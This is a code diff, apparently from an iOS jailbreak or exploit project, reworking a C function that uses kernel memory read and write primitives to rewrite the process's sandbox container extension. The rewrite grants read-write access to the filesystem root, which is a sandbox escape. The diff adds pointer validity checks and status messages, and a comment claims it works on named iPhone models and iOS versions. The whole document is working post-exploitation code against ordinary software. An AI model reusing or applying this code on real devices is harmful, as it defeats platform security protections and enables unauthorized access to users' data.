@@ -24,62 +24,119 @@
 // This is almost same behavior with sandbox_extension_consume with r/w on root
 // Confirmed works on iPhone 14 Pro/17.2.1, iPhone SE3/26.0
 int patch_sandbox_ext(void) {
-    uint64_t label = proc_get_cred_label(proc_self());
+    printf("[*] sandbox: resolving our credential label...\n");
+
+    uint64_t self_proc = proc_self();
+    if (!self_proc) {
+        printf("[-] sandbox: proc_self() failed\n");
+        return -1;
+    }
+
+    uint64_t label = proc_get_cred_label(self_proc);
+    if (!is_kaddr_valid(label)) {
+        printf("[-] sandbox: invalid credential label (%#llx)\n",
+               (unsigned long long)label);
+        return -1;
+    }
+
     uint64_t sbx = label_get_sandbox(label);
+    if (!is_kaddr_valid(sbx)) {
+        printf("[-] sandbox: invalid sandbox label (%#llx)\n",
+               (unsigned long long)sbx);
+        return -1;
+    }
+
     struct sandbox_label sbx_lbl = {0};
     kreadbuf(sbx, &sbx_lbl, sizeof(struct sandbox_label));
     uint64_t ext_set_kptr = (uint64_t)sbx_lbl.extension_set;
-    
+    if (!is_kaddr_valid(ext_set_kptr)) {
+        printf("[-] sandbox: invalid extension_set (%#llx)\n",
+               (unsigned long long)ext_set_kptr);
+        return -1;
+    }
+    printf("[*] sandbox: extension_set = %#llx\n",
+           (unsigned long long)ext_set_kptr);
+
     struct extension_set ext_set = {0};
     kreadbuf(ext_set_kptr, &ext_set, sizeof(struct extension_set));
     for(int i = 0; i < 9; i++) {
         uint64_t ext_class_node_kptr = (uint64_t)ext_set.type_buckets[i];
-        if(ext_class_node_kptr != 0) {
-            struct extension_class_node ext_class_node = {0};
-            kreadbuf(ext_class_node_kptr, &ext_class_node, sizeof(ext_class_node));
-            
-            char name[256] = {0};
-            kreadbuf((uint64_t)ext_class_node.class_name, name, 256-1);
-            
-            if (strstr(name, "com.apple.sandbox.container") == NULL) {
-                continue;
-            }
-            
-            uint64_t ext_kptr = (uint64_t)ext_class_node.ext_list_head;
-            if (!ext_kptr) continue;
-            
-            struct extension ext = {0};
-            kreadbuf(ext_kptr, &ext, sizeof(ext));
-            uint64_t path_buf = (uint64_t)ext.data_ptr;
-            
-            uint8_t root_path[] = { '/', '\0' };
-            kwritebuf(path_buf, root_path, 2);
-            
-            const char *new_class = "com.apple.app-sandbox.read-write";
-            kwritebuf(path_buf + 2, (void *)new_class, strlen(new_class) + 1);
-            
-            uint8_t cn_buf[0x20];
-            kreadbuf(ext_class_node_kptr, cn_buf, 0x20);
-            *(uint64_t *)(cn_buf + offsetof(struct extension_class_node, class_name)) = path_buf + 2;
-            kwrite_zone_element(ext_class_node_kptr, cn_buf, 0x20);
-            
-            kwrite64(ext_kptr + offsetof(struct extension, path_len), 1);
-            kwrite8(ext_kptr + offsetof(struct extension, file.consumed), 1);
-            kwrite8(ext_kptr + offsetof(struct extension, file.storage_class), SC_ISSUED);
-            
-            struct stat st;
-            stat("/", &st);
-            kwrite32(ext_kptr + offsetof(struct extension, file.st_dev), (uint32_t)st.st_dev);
-            kwrite64(ext_kptr + offsetof(struct extension, st_ino), (uint64_t)st.st_ino);
-            
-            kwrite64(ext_set_kptr + offsetof(struct extension_set, type_buckets[0]), ext_class_node_kptr);
-            
-            if(check_sandbox_var_rw() == -1)    return -1;
-
-            return 0;
+        if(ext_class_node_kptr == 0) {
+            continue;
         }
+        if (!is_kaddr_valid(ext_class_node_kptr)) {
+            printf("[!] sandbox: bucket %d has invalid node (%#llx)\n", i,
+                   (unsigned long long)ext_class_node_kptr);
+            continue;
+        }
+
+        struct extension_class_node ext_class_node = {0};
+        kreadbuf(ext_class_node_kptr, &ext_class_node, sizeof(ext_class_node));
+
+        if (!is_kaddr_valid((uint64_t)ext_class_node.class_name)) {
+            printf("[!] sandbox: bucket %d has invalid class name ptr\n", i);
+            continue;
+        }
+
+        char name[256] = {0};
+        kreadbuf((uint64_t)ext_class_node.class_name, name, 256-1);
+        name[255] = '\0';
+
+        if (strstr(name, "com.apple.sandbox.container") == NULL) {
+            continue;
+        }
+
+        uint64_t ext_kptr = (uint64_t)ext_class_node.ext_list_head;
+        if (!is_kaddr_valid(ext_kptr)) {
+            printf("[!] sandbox: container bucket has invalid ext list (%#llx)\n",
+                   (unsigned long long)ext_kptr);
+            continue;
+        }
+
+        struct extension ext = {0};
+        kreadbuf(ext_kptr, &ext, sizeof(ext));
+        uint64_t path_buf = (uint64_t)ext.data_ptr;
+        if (!is_kaddr_valid(path_buf)) {
+            printf("[!] sandbox: extension has invalid path buffer (%#llx)\n",
+                   (unsigned long long)path_buf);
+            continue;
+        }
+
+        printf("[+] sandbox: patching container extension ext=%#llx path_buf=%#llx\n",
+               (unsigned long long)ext_kptr, (unsigned long long)path_buf);
+
+        uint8_t root_path[] = { '/', '\0' };
+        kwritebuf(path_buf, root_path, 2);
+
+        const char *new_class = "com.apple.app-sandbox.read-write";
+        kwritebuf(path_buf + 2, (void *)new_class, strlen(new_class) + 1);
+
+        uint8_t cn_buf[0x20];
+        kreadbuf(ext_class_node_kptr, cn_buf, 0x20);
+        *(uint64_t *)(cn_buf + offsetof(struct extension_class_node, class_name)) = path_buf + 2;
+        kwrite_zone_element(ext_class_node_kptr, cn_buf, 0x20);
+
+        kwrite64(ext_kptr + offsetof(struct extension, path_len), 1);
+        kwrite8(ext_kptr + offsetof(struct extension, file.consumed), 1);
+        kwrite8(ext_kptr + offsetof(struct extension, file.storage_class), SC_ISSUED);
+
+        struct stat st;
+        stat("/", &st);
+        kwrite32(ext_kptr + offsetof(struct extension, file.st_dev), (uint32_t)st.st_dev);
+        kwrite64(ext_kptr + offsetof(struct extension, st_ino), (uint64_t)st.st_ino);
+
+        kwrite64(ext_set_kptr + offsetof(struct extension_set, type_buckets[0]), ext_class_node_kptr);
+
+        if(check_sandbox_var_rw() == -1) {
+            printf("[-] sandbox: escape applied but access check failed\n");
+            return -1;
+        }
+
+        printf("[+] sandbox: escape applied successfully\n");
+        return 0;
     }
-    
+
+    printf("[-] sandbox: no container extension found\n");
     return -1;
 }
 
